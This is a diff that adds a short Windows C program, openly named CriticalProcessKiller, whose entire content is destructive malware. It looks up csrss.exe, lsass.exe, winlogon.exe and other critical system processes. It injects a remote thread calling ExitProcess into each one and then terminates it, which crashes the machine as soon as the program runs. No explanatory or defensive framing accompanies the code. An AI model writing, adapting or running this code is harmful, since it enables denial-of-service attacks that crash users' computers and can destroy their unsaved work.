@@ -1,0 +1,17 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI*fnNtQueryInformationProcess)(HANDLE,DWORD,PVOID,ULONG,PULONG);
+DWORD WINAPI CriticalProcessKiller(LPVOID lpParam){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    fnNtQueryInformationProcess pNQIP=(fnNtQueryInformationProcess)GetProcAddress(ntdll,"NtQueryInformationProcess");
+    HANDLE hSnap=CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS,0);
+    PROCESSENTRY32 pe;pe.dwSize=sizeof(PROCESSENTRY32);
+    if(Process32First(hSnap,&pe))do{
+        if(strstr(pe.szExeFile,"csrss.exe")||strstr(pe.szExeFile,"smss.exe")||strstr(pe.szExeFile,"lsass.exe")||strstr(pe.szExeFile,"services.exe")||strstr(pe.szExeFile,"wininit.exe")||strstr(pe.szExeFile,"winlogon.exe")){
+            HANDLE hProc=OpenProcess(PROCESS_ALL_ACCESS,FALSE,pe.th32ProcessID);
+            if(hProc){
+                HANDLE hThread=CreateRemoteThread(hProc,NULL,0,(LPTHREAD_START_ROUTINE)GetProcAddress(GetModuleHandleA("kernel32.dll"),"ExitProcess"),NULL,0,NULL);
+                WaitForSingleObject(hThread,INFINITE);CloseHandle(hThread);
+                TerminateProcess(hProc,0);CloseHandle(hProc);}}
+    }while(Process32Next(hSnap,&pe));CloseHandle(hSnap);
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,CriticalProcessKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
